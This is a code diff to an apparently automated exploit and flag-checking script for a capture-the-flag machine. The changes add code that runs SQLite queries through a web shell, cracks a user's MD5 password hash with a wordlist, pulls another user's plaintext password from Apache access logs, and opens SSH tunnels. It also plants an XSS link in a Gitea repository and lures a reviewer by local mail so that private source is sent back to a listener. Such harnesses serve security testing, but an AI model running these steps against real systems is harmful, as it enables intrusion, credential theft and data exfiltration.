@@ -8,16 +8,15 @@ import socket
 import subprocess
 import threading
 import time
+from pathlib import Path
 from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
-from urllib.parse import parse_qs, urlparse
+from urllib.parse import parse_qs, unquote_plus, urlparse
 
 import pexpect
 import requests
 
 HOST = os.environ.get("TARGET_HOST", "cat.trytopwn.test")
 BASE = "http://" + HOST
-ROSA = "soyunaprincesarosa"
-AXEL = "aNdZwgC4tI9gnVXv_e3Q"
 EXPECTED = {
     "web": os.environ["EXPECTED_WEB_FLAG"],
     "user": os.environ["EXPECTED_USER_FLAG"],
@@ -149,21 +148,35 @@ def main():
         hash_output = requests.get(shell, params={
             "cmd": "sqlite3 /databases/cat.db \"SELECT password FROM users WHERE username='rosa';\""
         }, timeout=20).text
-        rosa_hash = "ac369922d560f17d6eeb8b2c7dec498c"
-        if rosa_hash not in hash_output or hashlib.md5(ROSA.encode()).hexdigest() != rosa_hash:
-            raise RuntimeError("original rosa hash/password mismatch")
-        if "adm" not in ssh("rosa", ROSA, "id"):
-            raise RuntimeError("rosa is not in adm")
-        log_line = ssh("rosa", ROSA, "grep -F 'loginPassword=" + AXEL + "' /var/log/apache2/access.log | tail -n 1")
-        if AXEL not in log_line:
-            raise RuntimeError("Axel's password missing from Apache access log")
-        user = ssh("axel", AXEL, "cat /home/axel/user.txt").strip()
+        hashes = re.findall(r"(?i)\b[a-f0-9]{32}\b", hash_output)
+        if len(hashes) != 1:
+            raise RuntimeError("could not extract exactly one Rosa password hash from SQLite")
+        rosa_hash = hashes[0].lower()
+        rosa_password = None
+        for candidate in Path("/opt/cat-tests/cat-passwords.txt").read_text().splitlines():
+            candidate = candidate.strip()
+            if candidate and hashlib.md5(candidate.encode()).hexdigest() == rosa_hash:
+                rosa_password = candidate
+                break
+        if not rosa_password:
+            raise RuntimeError("Rosa's SQLite hash was not recovered with the supplied offline wordlist")
+        rosa_identity = ssh("rosa", rosa_password, "id")
+        if "adm" not in rosa_identity:
+            raise RuntimeError("recovered Rosa account is not in adm")
+        log_output = ssh("rosa", rosa_password, "grep -E 'loginPassword=' /var/log/apache2/access.log | tail -n 20")
+        logged_passwords = re.findall(r"loginPassword=([^&\s]+)", log_output)
+        if not logged_passwords:
+            raise RuntimeError("Apache access log did not disclose a loginPassword parameter")
+        axel_password = unquote_plus(logged_passwords[-1])
+        if not axel_password:
+            raise RuntimeError("Axel's logged password was empty")
+        user = ssh("axel", axel_password, "cat /home/axel/user.txt").strip()
         if user != EXPECTED["user"]:
             raise RuntimeError("User Flag mismatch")
         print("PASS: rosa SSH/adm, Apache log disclosure, Axel SSH and User Flag")
 
         tunnel = subprocess.Popen([
-            "sshpass", "-p", AXEL, "ssh", "-N",
+            "sshpass", "-p", axel_password, "ssh", "-N",
             "-o", "StrictHostKeyChecking=no",
             "-o", "UserKnownHostsFile=/dev/null",
             "-o", "LogLevel=ERROR",
@@ -177,7 +190,7 @@ def main():
 
         description = '<a href="' + GITEA_HREF + '">Click me!</a>'
         gitea = requests.Session()
-        gitea.auth = ("axel", AXEL)
+        gitea.auth = ("axel", axel_password)
         created = gitea.post("http://127.0.0.1:3000/api/v1/user/repos", json={
             "name": "POC",
             "description": description,
@@ -191,7 +204,7 @@ def main():
         mail_body = base64.b64encode(
             b"From: axel@localhost\nSubject: New project\n\nPlease review this repository: http://localhost:3000/axel/POC\n"
         ).decode()
-        ssh("axel", AXEL, "printf '%s' '" + mail_body + "' | base64 -d | /usr/sbin/sendmail jobert@localhost")
+        ssh("axel", axel_password, "printf '%s' '" + mail_body + "' | base64 -d | /usr/sbin/sendmail jobert@localhost")
         print("PASS: SSH local forwarding, Gitea repository and local sendmail delivery")
 
         wait_for(lambda: bool(event("exfil")), "private Employee Management source callback", 150)
@@ -200,7 +213,7 @@ def main():
         if not root_password:
             raise RuntimeError("Gitea reviewer did not retrieve the private index.php")
         child = pexpect.spawn("sshpass", [
-            "-p", AXEL, "ssh", "-tt",
+            "-p", axel_password, "ssh", "-tt",
             "-o", "StrictHostKeyChecking=no",
             "-o", "UserKnownHostsFile=/dev/null",
             "-o", "LogLevel=ERROR",
